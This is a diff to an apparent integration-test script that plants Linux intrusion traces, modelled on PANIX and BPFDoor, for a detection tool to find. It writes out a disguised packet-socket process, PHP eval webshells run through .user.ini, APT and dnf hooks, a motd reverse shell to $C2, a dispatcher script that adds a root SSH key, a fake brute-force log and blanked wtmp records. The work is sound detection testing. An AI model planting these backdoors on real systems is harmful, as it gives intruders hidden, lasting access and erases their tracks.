@@ -8,7 +8,8 @@
 # The forms follow PANIX (https://github.com/Aegrah/PANIX), the persistence toolkit
 # used to test Linux detections. Payloads point at 192.0.2.10 (TEST-NET-1, never
 # routed) and are never executed by the test; the processes started here are copies
-# of sleep and socat listeners on ports 4444 and 4445.
+# of sleep, socat listeners on ports 4444 and 4445, and a python3 (or socat) copy that
+# holds a packet socket whose filter accepts nothing.
 #
 # Prints "MARK <name> <value>" lines for traces whose path depends on the
 # distribution; run.sh uses them as markers. "SKIP <name> <reason>" says a trace
@@ -269,6 +270,48 @@ else
 	oops "socat not installed"
 fi
 
+# --- passive backdoor (BPFDoor: a packet socket with a filter, no listening port) ----
+# BPFDoor copies itself to /dev/shm/kdmtmpflush, starts the copy under the name of a
+# system daemon and deletes the file. The stand-in is a copy of python3 that opens a
+# packet socket for all traffic with a classic BPF filter that accepts nothing, and
+# sleeps; where that does not start, a copy of socat holding the same kind of socket.
+step "packet socket holder from /dev/shm named like a daemon, file deleted (BPFDoor)"
+SNIFF=/dev/shm/kdmtmpflush
+sniffing() { # wait up to 5 s for a packet socket for all traffic
+	n=0
+	while [ $n -lt 10 ]; do
+		grep -q ' 0003 ' /proc/net/packet 2>/dev/null && return 0
+		sleep 0.5
+		n=$((n + 1))
+	done
+	return 1
+}
+planted_sniffer=0
+if command -v python3 >/dev/null 2>&1 && command -v bash >/dev/null 2>&1; then
+	{
+		echo 'import ctypes, socket, struct, time'
+		echo 's = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3))'
+		echo 'insn = ctypes.create_string_buffer(struct.pack("HBBI", 6, 0, 0, 0))'
+		echo 's.setsockopt(socket.SOL_SOCKET, 26, struct.pack("HL", 1, ctypes.addressof(insn)))'
+		echo 'time.sleep(3600)'
+	} >/dev/shm/.kdm
+	cp -L "$(command -v python3)" $SNIFF && chmod 755 $SNIFF
+	setsid bash -c 'exec -a "/sbin/udevd -d" /dev/shm/kdmtmpflush' </dev/shm/.kdm >/dev/null 2>&1 &
+	sniffing && planted_sniffer=1
+fi
+if [ $planted_sniffer = 0 ] && command -v socat >/dev/null 2>&1 && command -v bash >/dev/null 2>&1; then
+	nic=$(find /sys/class/net -mindepth 1 -maxdepth 1 ! -name lo | head -n 1)
+	cp -L "$(command -v socat)" $SNIFF && chmod 755 $SNIFF
+	setsid bash -c 'exec -a "/sbin/udevd -d" /dev/shm/kdmtmpflush -u "INTERFACE:$1" OPEN:/dev/null' sh "$(basename "${nic:-eth0}")" </dev/null >/dev/null 2>&1 &
+	sniffing && planted_sniffer=1
+fi
+rm -f $SNIFF /dev/shm/.kdm
+if [ $planted_sniffer = 1 ]; then
+	echo "MARK sniffer $SNIFF"
+else
+	echo "SKIP sniffer no packet socket could be opened here (no CAP_NET_RAW, or neither python3 nor socat)"
+fi
+
 # --- Docker (exposed API, then a container that mounts the host: TeamTNT, Kinsing) ------
 # Only files: the test containers have no Docker, and spoor reads Docker's records
 # from disk. The record is what `docker run --privileged --restart always -v /:/host
@@ -318,6 +361,58 @@ echo '<?php if (isset($_POST["c"])) { @eval($_POST["c"]); } ?>' >/var/www/html/w
 step "uploads .htaccess that runs pictures as PHP"
 mkdir -p /var/www/html/wp-content/uploads
 echo 'AddType application/x-httpd-php .jpg' >/var/www/html/wp-content/uploads/.htaccess
+step ".user.ini that runs an uploaded picture before every PHP page"
+# shellcheck disable=SC2016 # the PHP code is written literally
+echo '<?php if (isset($_POST["k"])) { @eval($_POST["k"]); } ?>' >/var/www/html/wp-content/uploads/x.jpg
+echo 'auto_prepend_file=/var/www/html/wp-content/uploads/x.jpg' >/var/www/html/.user.ini
+
+# --- event hooks (PANIX --package-manager, --motd) ---------------------------------------
+# Nothing below runs apt, dnf or a login, so the hooks stay dormant; the /tmp programs
+# they name do not exist.
+if [ -d /etc/apt/apt.conf.d ]; then
+	step "APT hook that starts a /tmp program at every apt-get update"
+	echo 'APT::Update::Pre-Invoke {"(nohup setsid /tmp/.apt-helper >/dev/null 2>&1 &)"};' >/etc/apt/apt.conf.d/01python-upgrades
+	echo "MARK pkghook /etc/apt/apt.conf.d/01python-upgrades"
+else
+	# shellcheck disable=SC2012 # fixed directory names, no odd names
+	plugdir=$(ls -d /usr/lib/python3*/site-packages/dnf-plugins 2>/dev/null | head -n 1)
+	if [ -n "$plugdir" ]; then
+		step "dnf plugin (and its settings file) that starts a /tmp program at every dnf run"
+		cat >"$plugdir/dnfcon.py" <<'PY'
+import dnf
+import os
+
+
+class DnfCon(dnf.Plugin):
+    name = "dnfcon"
+
+    def __init__(self, base, cli):
+        super(DnfCon, self).__init__(base, cli)
+        os.system("/tmp/.dnf-helper >/dev/null 2>&1 &")
+PY
+		printf '[main]\nenabled=1\n' >/etc/dnf/plugins/dnfcon.conf
+		echo "MARK pkghook $plugdir/dnfcon.py"
+	else
+		echo "SKIP pkghook no dnf plugin directory"
+	fi
+fi
+step "login message script with a reverse shell"
+mkdir -p /etc/update-motd.d
+cat >/etc/update-motd.d/137-python-upgrades <<MOTD
+#!/bin/sh
+nohup setsid bash -c 'bash -i >& /dev/tcp/$C2/1337 0>&1' >/dev/null 2>&1 &
+MOTD
+chmod 755 /etc/update-motd.d/137-python-upgrades
+step "network event script, named like a backup file, that adds a login key"
+# NetworkManager runs every name except ~, .rpmsave, .rpmorig, .rpmnew and .swp, so a
+# ".bak" script is live. Nothing here brings a connection up, so it stays dormant.
+mkdir -p /etc/NetworkManager/dispatcher.d
+cat >/etc/NetworkManager/dispatcher.d/90-ifup.bak <<'NMD'
+#!/bin/sh
+K=/root/.ssh/authorized_keys
+grep -q ops@backup "$K" 2>/dev/null || echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ7vq0b0cV1mC1o0mY2c9o2Vg5m0x2Qm1o4Tq8l0nB7f ops@backup" >>"$K"
+NMD
+chmod 755 /etc/NetworkManager/dispatcher.d/90-ifup.bak
 
 # --- dormant files in temporary and device directories -------------------------------
 # Nothing here runs: these are the traces of a dropper that was stopped, crashed or has
@@ -341,6 +436,77 @@ cat >/var/tmp/.cache/config.json <<EOF || oops "miner settings"
 EOF
 step "regular file among the device nodes in /dev"
 printf 'spoor-integration-test\n' >/dev/.udevdb-x || oops "/dev/.udevdb-x"
+# --- login records (a guessed password, and a log cleaner) ---------------------------
+# What a server with password logins shows after a guess succeeded: sixty refused
+# passwords from one address (203.0.113.50, TEST-NET-3) for the usual names, then one
+# accepted for root. Written in the form the distribution's logger uses: auth.log with
+# RFC 3339 stamps on Debian and Ubuntu, secure with traditional stamps on the RHEL
+# family. Nobody logs in: these are lines in a file.
+step "auth log: 60 failed passwords from 203.0.113.50, then an accepted one for root"
+if [ -f /etc/debian_version ]; then
+	authlog=/var/log/auth.log
+	stampfmt='+%Y-%m-%dT%H:%M:%S.000000+00:00'
+else
+	authlog=/var/log/secure
+	stampfmt='+%b %e %H:%M:%S'
+fi
+sshtag=sshd
+if [ -x /usr/libexec/openssh/sshd-session ] || [ -x /usr/lib/openssh/sshd-session ]; then
+	sshtag=sshd-session # OpenSSH 9.8 and later
+fi
+t0=$(($(date +%s) - 7200))
+i=0
+{
+	while [ $i -lt 60 ]; do
+		ts=$(TZ=UTC date -d "@$((t0 + i * 20))" "$stampfmt")
+		case $((i % 6)) in
+		0 | 1 | 2) echo "$ts spoor-it ${sshtag}[$((3000 + i))]: Failed password for root from 203.0.113.50 port $((40000 + i)) ssh2" ;;
+		*)
+			u=$(echo "admin oracle test" | cut -d' ' -f$((i % 6 - 2)))
+			echo "$ts spoor-it ${sshtag}[$((3000 + i))]: Invalid user $u from 203.0.113.50 port $((40000 + i))"
+			echo "$ts spoor-it ${sshtag}[$((3000 + i))]: Failed password for invalid user $u from 203.0.113.50 port $((40000 + i)) ssh2"
+			;;
+		esac
+		i=$((i + 1))
+	done
+	ts=$(TZ=UTC date -d "@$((t0 + 1300))" "$stampfmt")
+	echo "$ts spoor-it ${sshtag}[3100]: Accepted password for root from 203.0.113.50 port 40100 ssh2"
+	echo "$ts spoor-it ${sshtag}[3100]: pam_unix(sshd:session): session opened for user root(uid=0) by (uid=0)"
+} >>"$authlog" || oops "auth log lines"
+
+# What the classic log cleaners leave in /var/log/wtmp: the records of the intruder's
+# session overwritten with zeros, between real records. The record layout is glibc's:
+# 384 bytes on x86_64, 400 bytes (64-bit time) on aarch64.
+step "wtmp: three records blanked out between real ones"
+case $(uname -m) in
+x86_64 | i?86) wide=0 ;;
+*) wide=1 ;;
+esac
+# shellcheck disable=SC2059 # the format is the octal escape of one byte
+byte() { printf "\\$(printf '%03o' "$1")"; }
+le32() { byte $(($1 & 255)) && byte $(($1 >> 8 & 255)) && byte $(($1 >> 16 & 255)) && byte $(($1 >> 24 & 255)); }
+zeros() { head -c "$1" /dev/zero; }
+field() { printf '%s' "$1" && zeros $(($2 - ${#1})); } # field <text> <width>
+utrec() { # utrec <type> <pid> <line> <user> <host> <epoch> <a> <b> <c> <d>  (IPv4 address or 0 0 0 0)
+	le32 "$1" && le32 "$2" && field "$3" 32 && field "" 4 && field "$4" 32 && field "$5" 256 && zeros 4
+	if [ "$wide" = 1 ]; then
+		zeros 8 && le32 "$6" && zeros 12
+	else
+		zeros 4 && le32 "$6" && zeros 4
+	fi
+	byte "$7" && byte "$8" && byte "$9" && byte "${10}" && zeros 12 && zeros 20
+	[ "$wide" = 1 ] && zeros 4
+	return 0
+}
+now=$(date +%s)
+{
+	utrec 2 0 "~" reboot 6.1.0 $((now - 86400)) 0 0 0 0
+	utrec 7 2101 pts/0 guestx 10.0.0.5 $((now - 80000)) 10 0 0 5
+	zeros $((3 * (384 + 16 * wide)))
+	utrec 8 2101 pts/0 "" "" $((now - 70000)) 0 0 0 0
+	utrec 7 2207 pts/0 guestx 10.0.0.5 $((now - 60000)) 10 0 0 5
+} >>/var/log/wtmp || oops "wtmp records"
+
 # --- locked files and a hidden chattr (Kinsing, TeamTNT, 8220, Outlaw) ----------------
 # Droppers run "chattr +i" on their cron files, keys and programs so that cleanup
 # fails, and keep a copy of chattr under another name. The flag is set ONLY on files
